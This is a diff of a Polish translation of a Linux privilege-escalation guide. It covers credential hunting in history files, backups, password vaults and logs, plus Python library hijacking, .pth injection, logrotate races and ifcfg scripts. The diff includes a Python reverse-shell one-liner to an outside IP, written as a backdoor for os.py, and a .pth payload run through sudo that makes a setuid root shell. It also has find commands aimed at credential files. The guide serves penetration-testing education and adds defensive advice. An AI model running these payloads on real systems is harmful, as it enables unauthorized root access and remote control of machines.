-W przypadku czytelnych baz danych aplikacji sprawdź nazwy tabel i kolumn pod kątem nazw użytkowników i hashy haseł. Znalezienie hasha, odzyskanie hasła i potwierdzenie jego ponownego użycia dla konta lokalnego to osobne kroki; sam 32-znakowy ciąg szesnastkowy nie wystarcza, by stwierdzić, że jest to MD5 ani że zapewnia dostęp do konta.
+W przypadku czytelnych baz danych aplikacji sprawdź nazwy tabel i kolumn pod kątem nazw użytkowników i skrótów haseł. Znalezienie skrótu, odzyskanie hasła i potwierdzenie jego ponownego użycia na koncie lokalnym to odrębne kroki; ogólny ciąg 32 znaków szesnastkowych nie wystarcza, by wnioskować, że jest to MD5 lub że umożliwia dostęp do konta.
 
-### \*\_history, .sudo_as_admin_successful, profile, bashrc, httpd.conf, .plan, .htpasswd, .git-credentials, .rhosts, hosts.equiv, Dockerfile, docker-compose.yml files
+### <span class="translation-source-anchor" id="_history-sudo_as_admin_successful-profile-bashrc-httpdconf-plan-htpasswd-git-credentials-rhosts-hostsequiv-dockerfile-docker-composeyml-files"></span>\*\_pliki history, .sudo_as_admin_successful, profile, bashrc, httpd.conf, .plan, .htpasswd, .git-credentials, .rhosts, hosts.equiv, Dockerfile, docker-compose.yml
 
 ```bash
 find / -type f \( -name "*_history" -o -name ".sudo_as_admin_successful" -o -name ".profile" -o -name "*bashrc" -o -name "httpd.conf" -o -name "*.plan" -o -name ".htpasswd" -o -name ".git-credentials" -o -name "*.rhosts" -o -name "hosts.equiv" -o -name "Dockerfile" -o -name "docker-compose.yml" \) 2>/dev/null
 ```
 
-Jeśli w czytelnej historii powłoki znajduje się polecenie `sudo`, po którym następuje krótki wiersz przypominający hasło, ręcznie sprawdź sąsiednie wiersze. Hasło wpisane w zwykłym monicie `sudo` nie jest zapisywane w historii powłoki; kolejny wiersz może być przypadkowym wejściem do powłoki, ale nie stanowi dowodu, że hasło jest prawidłowe. Znacznik `.sudo_as_admin_successful` odnotowuje wcześniejsze użycie, a nie aktualne uprawnienia.
+Jeśli czytelna historia powłoki zawiera polecenie `sudo`, po którym następuje krótki wiersz przypominający hasło, ręcznie sprawdź sąsiednie wiersze. Hasło wpisane w zwykłym monicie `sudo` nie jest zapisywane w historii powłoki; kolejny wiersz to jedynie możliwe przypadkowe dane wejściowe powłoki, a nie dowód, że hasło jest poprawne. Znacznik `.sudo_as_admin_successful` świadczy o wcześniejszym użyciu, a nie o aktualnych uprawnieniach.
 
-### Ukryte pliki
+### <span class="translation-source-anchor" id="hidden-files"></span>Ukryte pliki
 
 ```bash
 find / -type f -iname ".*" -ls 2>/dev/null
 ```
 
-### **Skrypty/pliki binarne w PATH**
+### <span class="translation-source-anchor" id="scriptbinaries-in-path"></span>**Skrypty/pliki binarne w PATH**
 
 ```bash
 for d in `echo $PATH | tr ":" "\n"`; do find $d -name "*.sh" 2>/dev/null; done
 for d in `echo $PATH | tr ":" "\n"`; do find $d -type f -executable 2>/dev/null; done
 ```
 
-### **Pliki internetowe**
+### <span class="translation-source-anchor" id="web-files"></span>**Pliki WWW**
 
 ```bash
 ls -alhR /var/www/ 2>/dev/null
@@ -2176,44 +2178,44 @@ ls -alhR /usr/local/www/apache22/data/
 ls -alhR /opt/lampp/htdocs/ 2>/dev/null
 ```
 
-### **Kopie zapasowe**
+### <span class="translation-source-anchor" id="backups"></span>**Kopie zapasowe**
 
-Sprawdzaj czytelne pliki w katalogach kopii zapasowych, a także pliki, których **nazwy** zawierają `backup`: archiwum o nieczytelnej nazwie lub z rozszerzeniem wskazującym na szyfrowanie nadal może ujawniać stare dane aplikacji. Zaszyfrowane archiwum jest jedynie potencjalnym źródłem ujawnienia. Odzyskanie hasła, sprawdzenie zawartości archiwum, odzyskanie hasha aplikacji i ponowne użycie tego hasła do konta Unix to odrębne kroki, które trzeba zweryfikować; hash w archiwum nie dowodzi, że można zalogować się lokalnie.
+Sprawdź czytelne pliki w katalogach kopii zapasowych, a także pliki, których **nazwy** zawierają `backup`: archiwum o nieopisowej nazwie lub z rozszerzeniem wskazującym na szyfrowanie nadal może ujawniać stare dane aplikacji. Zaszyfrowane archiwum jest jedynie potencjalnym źródłem wycieku. Odzyskanie hasła, sprawdzenie jego zawartości, odzyskanie skrótu hasła aplikacji oraz potwierdzenie ponownego użycia tego hasła na koncie Unix to odrębne kwestie wymagające weryfikacji; skrót w archiwum nie dowodzi, że możliwe jest lokalne logowanie.
 
-Czytelne kopie zapasowe maszyn wirtualnych również wymagają sprawdzenia. Plik konfiguracyjny VirtualBox `.vbox` może wskazywać podłączone obrazy `.vdi` i zawierać metadane klucza szyfrowania dysku; [VirtualBox dokumentuje, że zaszyfrowany klucz danych jest przechowywany w konfiguracji maszyny wirtualnej](https://docs.oracle.com/en/virtualization/virtualbox/7.0/user/AdvancedTopics.html). Zanim będzie możliwe sprawdzenie dysku w trybie offline, dostępne muszą być zarówno konfiguracja, jak i obraz. Wolumin gościa może mieć własną [warstwę szyfrowania LUKS](https://gitlab.com/cryptsetup/cryptsetup/-/blob/main/man/cryptsetup.8.adoc), wymagającą osobnego klucza. Nawet po autoryzowanym odszyfrowaniu stare skrypty lub konfiguracja mogą zawierać hasło; zanim uznasz to za lokalną eskalację uprawnień, ustal, czy dane poświadczenia są aktualne dla konta na hoście i czy efektywna polityka `sudo` tego konta zezwala na wykonanie polecenia z podwyższonymi uprawnieniami. Podczas pasywnej enumeracji zinwentaryzuj ścieżki i uprawnienia bez kopiowania, odszyfrowywania ani montowania obrazów.
+Czytelne kopie zapasowe maszyn wirtualnych również należy sprawdzić. Konfiguracja VirtualBox `.vbox` może wskazywać dołączone obrazy `.vdi` i zawierać metadane zaszyfrowanego klucza dysku; [VirtualBox opisuje, że zaszyfrowany klucz danych jest przechowywany w konfiguracji maszyny wirtualnej](https://docs.oracle.com/en/virtualization/virtualbox/7.0/user/AdvancedTopics.html). Zarówno konfiguracja, jak i obraz muszą być dostępne, aby można było przeprowadzić analizę dysku w trybie offline. Wolumin gościa może mieć własną [warstwę szyfrowania LUKS](https://gitlab.com/cryptsetup/cryptsetup/-/blob/main/man/cryptsetup.8.adoc), która wymaga osobnego klucza. Nawet po autoryzowanym odszyfrowaniu stare skrypty lub konfiguracja mogą zawierać hasło; przed uznaniem tego za lokalną eskalację uprawnień ustal, czy dane poświadczenie jest aktualne dla konta na hoście oraz czy obowiązująca polityka `sudo` pozwala wykonać uprzywilejowane polecenie. Podczas pasywnej enumeracji zinwentaryzuj ścieżki i uprawnienia, nie kopiując, nie odszyfrowując ani nie montując obrazów.
 
-Przed wypakowaniem czegokolwiek sprawdź listę nazw plików w czytelnym archiwum: mogą się w nim znajdować ukryte pliki uwierzytelniające, kody odzyskiwania lub klucze SSH, nawet jeśli ich bieżące kopie są chronione. Nazwy plików wskazują jedynie trop; osobno zweryfikuj zawartość i ewentualne ponowne użycie danych logowania.
+Podczas sprawdzania czytelnego archiwum najpierw wyświetl nazwy jego elementów, zanim cokolwiek rozpakujesz: mogą się w nim znajdować ukryte pliki uwierzytelniające, kody odzyskiwania lub klucze SSH, nawet jeśli ich aktywne kopie są chronione. Nazwy plików są jedynie wskazówką; osobno zweryfikuj zawartość oraz ewentualne ponowne użycie danych konta.
 
-Priorytetowo sprawdzaj **czytelne archiwa należące do innego użytkownika** w katalogach kopii zapasowych, zwłaszcza archiwa należące do roota oraz te dostępne dzięki członkostwu w grupie. Stare archiwum może zawierać konfigurację lub sekret uwierzytelniający, nawet jeśli bieżąca kopia jest chroniona. W przypadku lokalnego interfejsu do zarządzania kopiami zapasowymi, takiego jak [Backrest](https://garethgeorge.github.io/backrest/), sprawdź efektywne konto usługi oraz to, czy użytkownik o niższych uprawnieniach może odczytać jej konfigurację lub uwierzytelnić się w interfejsie. Jego [haki](https://garethgeorge.github.io/backrest/docs/hooks) i [interfejs poleceń restic](https://github.com/garethgeorge/backrest/blob/main/proto/v1/service.proto) mogą działać z uprawnieniami usługi do plików i poleceń; sam nasłuch na loopback nie przesądza o skutkach. `passwordBcrypt` w Backrest to zakodowany w base64 hash bcrypt, a nie hasło w postaci jawnej; opisano go w [kodzie uwierzytelniania](https://github.com/garethgeorge/backrest/blob/main/internal/auth/auth.go). Zanim uznasz ujawnione archiwum lub interfejs za granicę uprawnień, potwierdź tożsamość usługi, użyteczność danych logowania oraz dostęp do odpowiedniego planu lub repozytorium.
+Priorytetowo sprawdź **czytelne archiwa należące do innego użytkownika** w katalogach kopii zapasowych, zwłaszcza archiwa należące do roota i dostępne dzięki członkostwu w grupie. Stare archiwum może zawierać konfigurację lub sekret uwierzytelniający, nawet jeśli aktywna kopia jest chroniona. W przypadku lokalnego interfejsu użytkownika kopii zapasowych, takiego jak [Backrest](https://garethgeorge.github.io/backrest/), sprawdź efektywne konto usługi oraz to, czy użytkownik o niższych uprawnieniach może odczytać jej konfigurację lub uwierzytelnić się w interfejsie. Jej [skrypty hook](https://garethgeorge.github.io/backrest/docs/hooks) i [interfejs poleceń restic](https://github.com/garethgeorge/backrest/blob/main/proto/v1/service.proto) mogą działać z uprawnieniami demona do plików i poleceń; samo nasłuchiwanie na interfejsie loopback nie przesądza o skutkach. `passwordBcrypt` Backrest to zakodowany w base64 hash bcrypt w jego [kodzie uwierzytelniania](https://github.com/garethgeorge/backrest/blob/main/internal/auth/auth.go), a nie hasło w postaci jawnej. Zanim uznasz ujawnione archiwum lub interfejs użytkownika za granicę uprawnień, potwierdź tożsamość usługi, dostępność prawidłowych poświadczeń oraz dostęp do odpowiedniego planu lub repozytorium.
 
 ```bash
 find /var /etc /bin /sbin /home /usr/local/bin /usr/local/sbin /usr/bin /usr/games /usr/sbin /root /tmp -type f \( -name "*backup*" -o -name "*\.bak" -o -name "*\.bck" -o -name "*\.bk" \) 2>/dev/null
 ```
 
-### Znane pliki zawierające hasła
+### <span class="translation-source-anchor" id="known-files-containing-passwords"></span>Znane pliki zawierające hasła
 
-Przeczytaj kod [**linPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS), który wyszukuje **różne pliki mogące zawierać hasła**.\
-**Innym interesującym narzędziem**, którego możesz użyć, jest [**LaZagne**](https://github.com/AlessandroZ/LaZagne) — aplikacja open source służąca do odzyskiwania wielu haseł zapisanych lokalnie na komputerach z systemami Windows, Linux i Mac.
+Przeczytaj kod [**linPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS) — wyszukuje on **różne potencjalne pliki mogące zawierać hasła**.\
+**Innym interesującym narzędziem** , którego możesz do tego użyć, jest [**LaZagne**](https://github.com/AlessandroZ/LaZagne) — aplikacja open source służąca do odzyskiwania wielu haseł przechowywanych na lokalnym komputerze z systemem Windows, Linux lub Mac.
 
-Jeśli plik `/etc/guacamole/guacamole.properties` jest dostępny do odczytu, sprawdź ustawienia połączenia z bazą danych `mysql-*`, `postgresql-*` lub `sqlserver-*`. Jeśli konto ma uprawnienia do odczytu tabel Guacamole JDBC, tabela `guacamole_connection_parameter` może zawierać zapisane wartości `username`, `password`, `private-key` lub `passphrase` dla SSH. Zacznij od identyfikatorów połączeń i nazw parametrów, a następnie sprawdź tylko odpowiednie wiersze; zapisana wartość może być dynamicznym tokenem lub odwołaniem do sejfu, a nie wielokrotnego użytku sekretem. Zobacz [schemat Guacamole JDBC](https://guacamole.apache.org/doc/gug/jdbc-auth-schema.html) oraz [parametry połączenia SSH](https://guacamole.apache.org/doc/gug/configuring-guacamole.html).
+Jeśli plik `/etc/guacamole/guacamole.properties` jest dostępny do odczytu, sprawdź ustawienia połączenia z bazą danych `mysql-*`, `postgresql-*` lub `sqlserver-*`. Jeśli konto ma uprawnienia do odczytu tabel JDBC Guacamole, `guacamole_connection_parameter` może zawierać zapisane wartości SSH: `username`, `password`, `private-key` lub `passphrase`. Zacznij od identyfikatorów połączeń i nazw parametrów, a następnie sprawdź tylko odpowiednie wiersze; zapisana wartość może być tokenem dynamicznym lub odwołaniem do skarbca, a nie sekretem nadającym się do ponownego użycia. Zobacz [schemat JDBC Guacamole](https://guacamole.apache.org/doc/gug/jdbc-auth-schema.html) i [parametry połączenia SSH](https://guacamole.apache.org/doc/gug/configuring-guacamole.html).
 
-Menedżer haseł [pswm](https://github.com/Julynx/pswm#usage) domyślnie przechowuje zaszyfrowany sejf w `~/.local/share/pswm/pswm`. Jeśli widzisz sejf innego użytkownika, sprawdź jego właściciela oraz to, czy Twoje konto rzeczywiście ma do niego dostęp do odczytu. Sama ścieżka do sejfu nie ujawnia danych logowania; odzyskanie hasła głównego, znalezienie hasła do konta, którego można użyć ponownie, i potwierdzenie uprawnień tego konta to odrębne kroki.
+[Menedżer haseł pswm](https://github.com/Julynx/pswm#usage) domyślnie przechowuje zaszyfrowany skarbiec w `~/.local/share/pswm/pswm`. Jeśli skarbiec innego użytkownika jest widoczny, sprawdź, do kogo należy i czy Twoje konto rzeczywiście może go odczytać. Sama ścieżka do skarbca nie ujawnia poświadczeń; odzyskanie hasła głównego, znalezienie hasła do konta nadającego się do ponownego użycia oraz potwierdzenie uprawnień tego konta to odrębne kroki.
 
-Domyślną bazą danych [Passpie](https://passpie.readthedocs.io/en/latest/faq.html#what-is-a-passpie-database) jest `~/.passpie/`, zawierająca plik `.keys` z pękiem kluczy oraz zaszyfrowane pliki poświadczeń `.pass` w katalogach grup. Widoczny katalog bazy danych to jedynie wskazówka dotycząca ścieżki: potwierdź dostęp do klucza i odpowiedniego zaszyfrowanego wpisu, sprawdź, czy wymagane jest hasło główne, oraz ustal, czy odzyskane poświadczenie należy do konta z większymi uprawnieniami. Passpie obsługuje również [niestandardowe ścieżki baz danych](https://passpie.readthedocs.io/en/latest/getting_started.html#multiple-databases), więc domyślna ścieżka nie obejmuje wszystkich możliwości. Automatyczne wyszukiwanie powinno wyświetlać metadane bez eksportowania poświadczeń ani wypisywania materiału kluczowego.
+[Domyślna baza danych Passpie](https://passpie.readthedocs.io/en/latest/faq.html#what-is-a-passpie-database) znajduje się w `~/.passpie/`; zawiera pęk kluczy `.keys` oraz zaszyfrowane pliki poświadczeń `.pass` w katalogach grup. Widoczny katalog bazy danych wskazuje jedynie ścieżkę: potwierdź dostęp do klucza i odpowiedniego zaszyfrowanego wpisu, sprawdź, czy wymagane jest hasło główne, oraz ustal, czy odzyskane poświadczenie należy do konta z wyższymi uprawnieniami. Passpie obsługuje również [własne ścieżki do baz danych](https://passpie.readthedocs.io/en/latest/getting_started.html#multiple-databases), więc domyślna ścieżka nie obejmuje wszystkich możliwości. Automatyczne wyszukiwanie powinno wyświetlać metadane bez eksportowania poświadczeń ani ujawniania materiału kluczowego.
 
-### Logi
+### <span class="translation-source-anchor" id="logs"></span>Dzienniki
 
-Jeśli możesz odczytywać logi, możesz znaleźć **interesujące/poufne informacje**. Im bardziej nietypowy jest log, tym ciekawszy będzie (prawdopodobnie).\
-Ponadto niektóre źle skonfigurowane (z backdoorem?) **logi audytowe** mogą umożliwiać **zapisywanie haseł** w logach audytowych, jak wyjaśniono w tym artykule: [https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/).<sup>[[36]](#references)</sup>
+Jeśli możesz odczytywać logi, możesz znaleźć w nich **interesujące/poufne informacje**. Im dziwniejszy log, tym będzie ciekawszy (prawdopodobnie).\
+Ponadto niektóre „**źle**” skonfigurowane (z backdoorami?) **logi audytu** mogą pozwalać na **zapisywanie haseł** w logach audytu, jak wyjaśniono w tym wpisie: [https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux/).<sup>[[36]](#references)</sup>
 
 ```bash
 aureport --tty | grep -E "su |sudo " | sed -E "s,su|sudo,${C}[1;31m&${C}[0m,g"
 grep -RE 'comm="su"|comm="sudo"' /var/log* 2>/dev/null
 ```
 
-Aby **odczytywać logi, grupa** [**adm**](../../user-information/interesting-groups-linux-pe/index.html#adm-group) będzie bardzo pomocna.
+Do **odczytywania logów przyda się grupa** [**adm**](../../user-information/interesting-groups-linux-pe/index.html#adm-group).
 
-### Pliki powłoki
+### <span class="translation-source-anchor" id="shell-files"></span>Pliki powłoki
 
 ```bash
 ~/.bash_profile # if it exists, read it once when you log in to the shell
@@ -2226,28 +2228,28 @@ Aby **odczytywać logi, grupa** [**adm**](../../user-information/interesting-gro
 ~/.zshrc #zsh shell
 ```
 
-### Generic Creds Search/Regex
+### <span class="translation-source-anchor" id="generic-creds-searchregex"></span>Wyszukiwanie poświadczeń / wyrażeń regularnych
 
-Warto też sprawdzić, czy pliki zawierają słowo „**password**” w **nazwie** lub treści, a także poszukać adresów IP i e-maili w logach oraz regexów hashy.\
-Nie będę tu opisywać, jak to zrobić, ale jeśli Cię to interesuje, możesz sprawdzić ostatnie kontrole wykonywane przez [**linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/blob/master/linPEAS/linpeas.sh).
+Warto też sprawdzić pliki zawierające słowo „**hasło**” w **nazwie** lub w **treści**, a także wyszukać adresy IP, adresy e-mail i wzorce hashy w logach.\
+Nie będę tutaj opisywać, jak to wszystko zrobić, ale jeśli Cię to interesuje, możesz sprawdzić ostatnie kontrole wykonywane przez [**linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/blob/master/linPEAS/linpeas.sh).
 
-## Pliki z prawem zapisu
+## <span class="translation-source-anchor" id="writable-files"></span>Pliki z prawem zapisu
 
-### Python library hijacking
+### <span class="translation-source-anchor" id="python-library-hijacking"></span>Przejęcie bibliotek Pythona
 
-Jeśli wiesz, **skąd** zostanie uruchomiony skrypt Pythona, i **możesz zapisywać w** tym folderze albo modyfikować biblioteki Pythona, możesz zmodyfikować bibliotekę OS i ją zbackdoorować (jeśli możesz zapisywać w miejscu, z którego uruchomiony zostanie skrypt Pythona, skopiuj i wklej bibliotekę os.py).
+Jeśli wiesz, **gdzie** zostanie uruchomiony skrypt Pythona, i **możesz zapisywać w tym** katalogu albo **modyfikować biblioteki Pythona**, możesz zmodyfikować bibliotekę systemu operacyjnego i umieścić w niej backdoora (jeśli możesz zapisywać w katalogu, w którym zostanie uruchomiony skrypt Pythona, skopiuj tam bibliotekę os.py).
 
-Aby **zbackdoorować bibliotekę**, dodaj na końcu biblioteki os.py następujący wiersz (zmień IP i PORT):
+Aby **umieścić backdoora w bibliotece** , wystarczy dodać na końcu biblioteki os.py następujący wiersz (zmień adres IP i port):
 
 ```python
 import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.14.14",5678));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);
 ```
 
-#### Plik `.pth` z prawem zapisu przetwarzany przez `site.addsitedir()`
+#### <span class="translation-source-anchor" id="writable-pth-processed-by-siteaddsitedir"></span>Plik `.pth` z prawem zapisu przetwarzany przez `site.addsitedir()`
 
-Nie traktuj `site.addsitedir(DIR)` jako odpowiednika `sys.path.append(DIR)`. Ta funkcja przetwarza również każdy plik `*.pth` w `DIR`. Wiersz zaczynający się od `import`, po którym następuje spacja lub tabulator, jest wykonywany jako kod Python. Wiersze zawierające ścieżki są natomiast rozwiązywane względem katalogu site i dodawane tylko wtedy, gdy wskazane ścieżki istnieją.<sup>[[38]](#references)</sup>
+Nie traktuj `site.addsitedir(DIR)` jako odpowiednika `sys.path.append(DIR)`. Ta funkcja przetwarza również każdy plik `*.pth` w katalogu `DIR`. Wiersz zaczynający się od `import`, po którym następuje spacja lub tabulator, jest wykonywany jako kod Pythona. Wiersze zawierające ścieżki są natomiast rozwiązywane względem katalogu site i dodawane tylko wtedy, gdy wskazane ścieżki istnieją.<sup>[[38]](#references)</sup>
 
-Dochodzi do eskalacji uprawnień, gdy program Python dozwolony przez sudo lub w inny sposób działający z podwyższonymi uprawnieniami wywołuje `site.addsitedir()` dla katalogu, który jest zapisywalny przez bieżącego użytkownika lub jedną z grup, do których należy. Kod z pliku `.pth` jest wykonywany podczas konfigurowania ścieżki importu przez program działający z podwyższonymi uprawnieniami, zanim program rozpocznie wykonywanie swojej zwykłej czynności.<sup>[[38]](#references)[[39]](#references)</sup>
+Może to prowadzić do eskalacji uprawnień, gdy program Pythona uruchamiany przez sudo lub w inny sposób z podwyższonymi uprawnieniami wywołuje `site.addsitedir()` dla katalogu, w którym bieżący użytkownik lub jedna z jego grup może zapisywać. Kod z pliku `.pth` jest wykonywany podczas konfigurowania ścieżki importu przez uprzywilejowany program, zanim zostanie uruchomiona jego właściwa funkcja.<sup>[[38]](#references)[[39]](#references)</sup>
 
 ```bash
 # Find explicit consumers and inspect every selected directory's ownership
@@ -2260,7 +2262,7 @@ printf '%s\n' "import os; os.system('id')" > /opt/app/plugins/dev/probe.pth
 sudo /usr/bin/python3 /opt/app/controller.py status
 ```
 
-Wykonywalna zawartość pliku `.pth` musi mieścić się w jednym wierszu, ale średniki pozwalają umieścić w nim kilka instrukcji. Na przykład ścieżka wykonywana z uprawnieniami roota może utworzyć kopię Basha z ustawionym setuid; uruchom Basha z opcją `-p`, aby zachował efektywny identyfikator.<sup>[[39]](#references)</sup>
+Wykonywalna zawartość pliku `.pth` musi mieścić się w jednym wierszu, ale średniki pozwalają umieścić w nim kilka instrukcji. Na przykład ścieżka wykonywania z uprawnieniami roota może utworzyć kopię Basha z ustawionym bitem setuid; uruchom Basha z opcją `-p`, aby zachował efektywny identyfikator użytkownika.<sup>[[39]](#references)</sup>
 
 ```bash
 printf '%s\n' "import os; os.system('cp /bin/bash /tmp/rootshell; chmod 4755 /tmp/rootshell')" \
@@ -2269,28 +2271,28 @@ sudo /usr/bin/python3 /opt/app/controller.py status
 /tmp/rootshell -p
 ```
 
-Opcja `-S` wyłącza tylko automatyczną inicjalizację `site` przez Pythona. Nie chroni programu, który jawnie importuje `site` i wywołuje `site.addsitedir()`. Usuń katalogi zapisywalne przez atakującego z uprzywilejowanych ścieżek importu i wymagaj, aby katalog oraz jego pliki `.pth` należały wyłącznie do uprzywilejowanego administratora i były zapisywalne tylko przez niego.<sup>[[38]](#references)[[39]](#references)</sup>
+Opcja `-S` wyłącza jedynie automatyczną inicjalizację `site` przez Pythona. Nie chroni programu, który jawnie importuje `site` i wywołuje `site.addsitedir()`. Usuń katalogi zapisywalne przez atakującego z uprzywilejowanych ścieżek importu i wymagaj, aby katalog oraz jego pliki `.pth` należały wyłącznie do uprzywilejowanego administratora, który jako jedyny może w nich zapisywać.<sup>[[38]](#references)[[39]](#references)</sup>
 
-### Wykorzystanie logrotate
+### <span class="translation-source-anchor" id="logrotate-exploitation"></span>Wykorzystanie logrotate
 
-Uprzywilejowane zadanie `logrotate` może utworzyć ścieżkę umożliwiającą zapis do plików należących do innych użytkowników, jeśli podczas rotacji faktycznie obraca log znajdujący się w katalogu, który użytkownik o niższych uprawnieniach może podmienić lub przekierować. Sama możliwość zapisu do logu jest tylko wskazówką. Sprawdź dokładną aktywną regułę oraz jej dyrektywy `create`, `olddir` i `su`; efektywną tożsamość użytkownika harmonogramu; prawa zapisu i wyszukiwania do katalogu nadrzędnego logu; a także to, czy zainstalowana kompilacja i polityka zezwalają na zmianę miejsca docelowego. Późniejsza uprzywilejowana powłoka musi również wczytać utworzony plik, aby zapis do pliku startowego doprowadził do wykonania poleceń. Sprawdź harmonogram, regułę, wersję/pakiet oraz metadane ścieżek, nie wywołując rotacji ani nie próbując wykorzystać wyścigu.
+Uprzywilejowane zadanie `logrotate` może umożliwić zapis pliku między kontami użytkowników, jeśli faktycznie rotuje log znajdujący się w katalogu, który użytkownik o niższych uprawnieniach może podmienić lub przekierować podczas rotacji. Sam fakt, że log jest zapisywalny, to jedynie wskazówka. Sprawdź dokładnie aktywną regułę i jej dyrektywy `create`, `olddir` oraz `su`; efektywną tożsamość użytkownika harmonogramu; prawa zapisu i wyszukiwania w katalogu nadrzędnym logu; a także to, czy zainstalowana kompilacja i polityka zezwalają na zmianę miejsca docelowego. Aby zapis do pliku startowego doprowadził do wykonania poleceń, później uruchomiona uprzywilejowana powłoka musi również wczytać utworzony plik. Sprawdź harmonogram, regułę, wersję i sposób pakowania oraz metadane ścieżek, nie wywołując rotacji ani nie próbując przeprowadzać wyścigu.
 
 > [!TIP]
-> Nie traktuj wersji `3.18.0` ani żadnego innego numeru wersji jako jedynej granicy podatności. [Dziennik zmian upstream](https://github.com/logrotate/logrotate/blob/main/ChangeLog.md) odnotowuje utwardzanie obsługi katalogów i symlinków w kilku wydaniach, a dystrybucje mogą przenosić poprawki do starszych wersji. [Podręcznik upstream](https://github.com/logrotate/logrotate/blob/main/logrotate.8.in) zaleca użycie `su`, gdy root obraca logi w katalogach kontrolowanych przez użytkowników nieuprzywilejowanych; zweryfikuj efektywną regułę i rzeczywiste zachowanie.
+> Nie traktuj wersji `3.18.0` ani żadnego samego numeru wersji jako granicy określającej podatność na wykorzystanie. [Historia zmian projektu](https://github.com/logrotate/logrotate/blob/main/ChangeLog.md) odnotowuje poprawki zabezpieczeń katalogów i dowiązań symbolicznych w wielu wydaniach, a dystrybucje mogą przenosić poprawki do starszych wersji. [Podręcznik projektu](https://github.com/logrotate/logrotate/blob/main/logrotate.8.in) zaleca użycie `su`, gdy root rotuje logi w katalogach kontrolowanych przez użytkowników bez uprawnień; zweryfikuj aktywną regułę i rzeczywiste działanie.
 
-Bardziej szczegółowe informacje o podatności można znaleźć na tej stronie: [https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition).<sup>[[37]](#references)</sup>
+Więcej szczegółowych informacji o luce można znaleźć na tej stronie: [https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition).<sup>[[37]](#references)</sup>
 
-Możesz wykorzystać tę podatność za pomocą [**logrotten**](https://github.com/whotwagner/logrotten).
+Możesz wykorzystać tę lukę za pomocą [**logrotten**](https://github.com/whotwagner/logrotten).
 
-Ta podatność jest bardzo podobna do [**CVE-2016-1247**](https://www.cvedetails.com/cve/CVE-2016-1247/) **(logi nginx),** dlatego gdy znajdziesz możliwość modyfikowania logów, sprawdź, kto nimi zarządza, i czy możesz podnieść uprawnienia, zastępując logi symlinkami.
+Ta podatność jest bardzo podobna do [**CVE-2016-1247**](https://www.cvedetails.com/cve/CVE-2016-1247/) **(logi nginx),** więc gdy tylko znajdziesz możliwość modyfikowania logów, sprawdź, kto nimi zarządza, i czy możesz eskalować uprawnienia, zastępując logi dowiązaniami symbolicznymi.
 
-### /etc/sysconfig/network-scripts/ (Centos/Redhat)
+### <span class="translation-source-anchor" id="etcsysconfignetwork-scripts-centosredhat"></span>/etc/sysconfig/network-scripts/ (CentOS/Red Hat)
 
 **Odnośnik do podatności:** [**https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure\&qid=e026a0c5f83df4fd532442e1324ffa4f**](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f).<sup>[[20]](#references)</sup>
 
-Plik `ifcfg-*` jest wskazówką do dalszej weryfikacji, jeśli użytkownik o niższych uprawnieniach może go utworzyć lub zmienić **i** uprzywilejowana ścieżka aktywacji sieci odczyta właśnie ten plik. Sprawdź efektywne uprawnienia do pliku i katalogu, wybrany interfejs, zainstalowaną implementację `ifup`/`ifdown` oraz to, kto ją wywołuje. Sam zapisywalny plik nie powoduje wykonania kodu. [Podręcznik sieciowy Red Hat dla RHEL 7](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/7/html/networking_guide/sec-using_networkmanager_with_sysconfig_files) rozróżnia starsze skrypty sieciowe od NetworkManager: ten drugi sam nie uruchamia tych pierwszych. [Dokumentacja RHEL 8](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/8/html/configuring_and_managing_networking/assembly_legacy-network-scripts-support-in-rhel_configuring-and-managing-networking) podaje, że domyślne `ifup`/`ifdown` korzystają z NetworkManager, natomiast opcjonalny pakiet starszych skryptów dostarcza skrypty powłoki.
+Plik `ifcfg-*` warto sprawdzić, gdy użytkownik o niższych uprawnieniach może go utworzyć lub zmienić **i** uprzywilejowana ścieżka aktywacji sieci odczyta właśnie ten plik. Sprawdź efektywne uprawnienia do pliku i katalogu, wybrany interfejs, zainstalowaną implementację `ifup`/`ifdown` oraz to, kto ją wywołuje. Sama możliwość zapisu do pliku nie powoduje wykonania. [Przewodnik Red Hat dotyczący sieci w RHEL 7](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/7/html/networking_guide/sec-using_networkmanager_with_sysconfig_files) rozróżnia starsze skrypty sieciowe od NetworkManagera: ten drugi sam nie uruchamia tych pierwszych. [Dokumentacja RHEL 8](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/8/html/configuring_and_managing_networking/assembly_legacy-network-scripts-support-in-rhel_configuring-and-managing-networking) podaje, że domyślne `ifup`/`ifdown` korzystają z NetworkManagera, a opcjonalny pakiet zgodności ze starszymi rozwiązaniami dostarcza skrypty powłoki.
 
-W systemie rzeczywiście używającym uprzywilejowanych starszych skryptów nieujęte w cudzysłowy przypisanie w pliku `ifcfg-*`, które jest interpretowane przez powłokę, takie jak `NAME=`, może przekroczyć granicę prowadzącą do wykonania kodu. Zweryfikuj dokładny parser, wartość i ścieżkę aktywacji; nie zakładaj interpretacji przez powłokę na podstawie samej nazwy pliku ani obecności NetworkManager. Wrapper dozwolony przez sudo, który zapisuje dane wejściowe użytkownika do pliku `ifcfg-*`, a następnie wywołuje starsze `ifup`, stanowi odrębną drogę do przekroczenia tej granicy, nawet jeśli użytkownik nie może bezpośrednio edytować pliku.
